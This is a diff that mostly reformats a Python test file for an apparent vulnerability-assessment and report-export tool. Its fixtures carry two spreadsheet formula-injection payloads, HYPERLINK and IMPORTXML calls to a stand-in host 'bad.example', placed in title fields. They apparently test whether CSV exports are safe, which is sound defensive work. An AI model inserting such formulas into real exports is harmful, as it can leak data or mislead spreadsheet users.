@@ -71,7 +71,11 @@ def _seed_assessment_fixtures(store: InMemoryStore) -> _FixtureBundle:
         store, tenant_id=tenant.id, domain_id=d_prod.id, name="Windows Fleet", slug="win-fleet"
     )
     g_corp = seed_group(
-        store, tenant_id=tenant.id, domain_id=d_corp.id, name="Corp Endpoints", slug="corp-endpoints"
+        store,
+        tenant_id=tenant.id,
+        domain_id=d_corp.id,
+        name="Corp Endpoints",
+        slug="corp-endpoints",
     )
 
     a_ubuntu = seed_asset(
@@ -180,7 +184,7 @@ def _seed_assessment_fixtures(store: InMemoryStore) -> _FixtureBundle:
         tenant_id=tenant.id,
         external_id="CVE-2024-7264",
         cve_id="CVE-2024-7264",
-        title="=HYPERLINK(\"http://bad.example\",\"Click\") curl ASN.1 parser issue",
+        title='=HYPERLINK("http://bad.example","Click") curl ASN.1 parser issue',
         severity=Severity.HIGH.value,
         cvss_score=7.5,
         epss_score=0.14,
@@ -539,7 +543,11 @@ def test_pure_snapshot_diff_and_export_formats_from_fixtures() -> None:
                 last_seen_at=now - timedelta(minutes=5),
                 is_kev=True,
                 match_confidence="high",
-                match_evidence={"ecosystem": "deb", "package_name": "openssl", "fixed_version": "3.0.2"},
+                match_evidence={
+                    "ecosystem": "deb",
+                    "package_name": "openssl",
+                    "fixed_version": "3.0.2",
+                },
             ),
             AssessmentFindingInput(
                 id=uuid4(),
@@ -555,7 +563,11 @@ def test_pure_snapshot_diff_and_export_formats_from_fixtures() -> None:
                 first_seen_at=now - timedelta(days=5),
                 last_seen_at=now - timedelta(minutes=5),
                 match_confidence="high",
-                match_evidence={"ecosystem": "deb", "package_name": "curl", "fixed_version": "8.5.1"},
+                match_evidence={
+                    "ecosystem": "deb",
+                    "package_name": "curl",
+                    "fixed_version": "8.5.1",
+                },
             ),
         ],
         config_results=cfg_results,
@@ -584,7 +596,11 @@ def test_pure_snapshot_diff_and_export_formats_from_fixtures() -> None:
                 last_seen_at=now,
                 is_kev=True,
                 match_confidence="high",
-                match_evidence={"ecosystem": "deb", "package_name": "openssl", "fixed_version": "3.0.2"},
+                match_evidence={
+                    "ecosystem": "deb",
+                    "package_name": "openssl",
+                    "fixed_version": "3.0.2",
+                },
             ),
             AssessmentFindingInput(
                 id=uuid4(),
@@ -600,7 +616,11 @@ def test_pure_snapshot_diff_and_export_formats_from_fixtures() -> None:
                 first_seen_at=now - timedelta(days=5),
                 last_seen_at=now,
                 match_confidence="high",
-                match_evidence={"ecosystem": "deb", "package_name": "curl", "fixed_version": "8.5.1"},
+                match_evidence={
+                    "ecosystem": "deb",
+                    "package_name": "curl",
+                    "fixed_version": "8.5.1",
+                },
             ),
             AssessmentFindingInput(
                 id=uuid4(),
@@ -617,7 +637,11 @@ def test_pure_snapshot_diff_and_export_formats_from_fixtures() -> None:
                 last_seen_at=now,
                 is_kev=True,
                 match_confidence="high",
-                match_evidence={"ecosystem": "deb", "package_name": "openssh-server", "fixed_version": "9.6p1-4"},
+                match_evidence={
+                    "ecosystem": "deb",
+                    "package_name": "openssh-server",
+                    "fixed_version": "9.6p1-4",
+                },
             ),
         ],
         config_results=cfg_results,
@@ -686,7 +710,7 @@ def test_pure_snapshot_diff_and_export_formats_from_fixtures() -> None:
     exec_csv = build_assessment_export_bundle(
         {
             **assessment_dict,
-            "title": "=IMPORTXML(\"http://bad.example\",\"/\")",
+            "title": '=IMPORTXML("http://bad.example","/")',
         },
         report_type="executive_summary",
         export_format="csv",
@@ -706,7 +730,10 @@ def test_pure_snapshot_diff_and_export_formats_from_fixtures() -> None:
     assert sarif_doc["version"] == "2.1.0"
     assert sarif_doc["runs"][0]["tool"]["driver"]["name"].startswith("Kavach")
     assert len(sarif_doc["runs"][0]["results"]) == 3
-    assert sarif_doc["runs"][0]["results"][0]["properties"]["testRequiredNotice"] == TEST_REQUIRED_NOTICE
+    assert (
+        sarif_doc["runs"][0]["results"][0]["properties"]["testRequiredNotice"]
+        == TEST_REQUIRED_NOTICE
+    )
 
     json_bundle = build_assessment_export_bundle(
         assessment_dict,
